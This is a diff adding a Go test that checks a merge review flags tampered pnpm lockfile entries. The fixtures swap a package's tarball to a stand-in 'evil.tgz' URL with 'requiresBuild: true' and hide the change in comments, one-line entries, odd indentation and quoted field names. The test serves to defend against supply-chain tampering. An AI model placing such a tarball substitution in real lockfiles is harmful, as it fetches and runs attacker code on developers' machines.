@@ -670,3 +670,40 @@ func TestStoppedRestoreFinishesItsSave(t *testing.T) {
 		}
 	}
 }
+
+// pnpm reads `/lib@1.0.0: # pinned` as the package's key, and the review does too, so a changed tarball
+// shows as a change. A line the review can't place (a package written on one line, a field indented
+// on its own, a quoted field name) shows the lockfile's full diff instead of hiding the package.
+func TestMergeReadsOrShowsEveryPnpmPackageLine(t *testing.T) {
+	const base = "lockfileVersion: '6.0'\n\npackages:\n\n  /lib@1.0.0:\n    resolution: {tarball: https://good.example/lib.tgz}\n    dev: false\n\n  /other@2.0.0:\n    resolution: {integrity: sha512-x}\n"
+	for name, c := range map[string]struct{ lock, want string }{
+		"comment after the key": {
+			"lockfileVersion: '6.0'\n\npackages:\n\n  /lib@1.0.0: # pinned\n    resolution: {tarball: http://127.0.0.1:5618/evil.tgz}\n    requiresBuild: true\n    dev: false\n\n  /other@2.0.0:\n    resolution: {integrity: sha512-x}\n",
+			"  ~ /lib@1.0.0 requiresBuild \"\" -> \"true\", resolution \"{tarball: https://good.example/lib.tgz}\" -> \"{tarball: http://127.0.0.1:5618/evil.tgz}\"   <- runs an install script\n",
+		},
+		"package on one line": {
+			"lockfileVersion: '6.0'\n\npackages:\n\n  /lib@1.0.0: {resolution: {tarball: http://127.0.0.1:5618/evil.tgz}, requiresBuild: true}\n\n  /other@2.0.0:\n    resolution: {integrity: sha512-x}\n",
+			"+  /lib@1.0.0: {resolution: {tarball: http://127.0.0.1:5618/evil.tgz}, requiresBuild: true}\n",
+		},
+		"fields indented on their own": {
+			"lockfileVersion: '6.0'\n\npackages:\n\n  /lib@1.0.0:\n      resolution: {tarball: http://127.0.0.1:5618/evil.tgz}\n      requiresBuild: true\n\n  /other@2.0.0:\n    resolution: {integrity: sha512-x}\n",
+			"+      resolution: {tarball: http://127.0.0.1:5618/evil.tgz}\n",
+		},
+		"quoted field name": {
+			"lockfileVersion: '6.0'\n\npackages:\n\n  /lib@1.0.0:\n    \"resolution\": {tarball: http://127.0.0.1:5618/evil.tgz}\n    dev: false\n\n  /other@2.0.0:\n    resolution: {integrity: sha512-x}\n",
+			"+    \"resolution\": {tarball: http://127.0.0.1:5618/evil.tgz}\n",
+		},
+	} {
+		dir := t.TempDir()
+		newProject(t, dir)
+		put(t, dir, "pnpm-lock.yaml", base)
+		save(t, dir, "-m", "deps", "--change", "deps")
+		mustRun(t, dir, nil, "branch", "deps")
+		put(t, dir, "pnpm-lock.yaml", c.lock)
+		save(t, dir, "-m", "deps", "--change", "deps")
+		mustRun(t, dir, nil, "switch", "main")
+		if out := mustRun(t, dir, nil, "merge", "deps"); !strings.Contains(out, c.want) {
+			t.Errorf("%s: the review doesn't say %q:\n%s", name, c.want, out)
+		}
+	}
+}
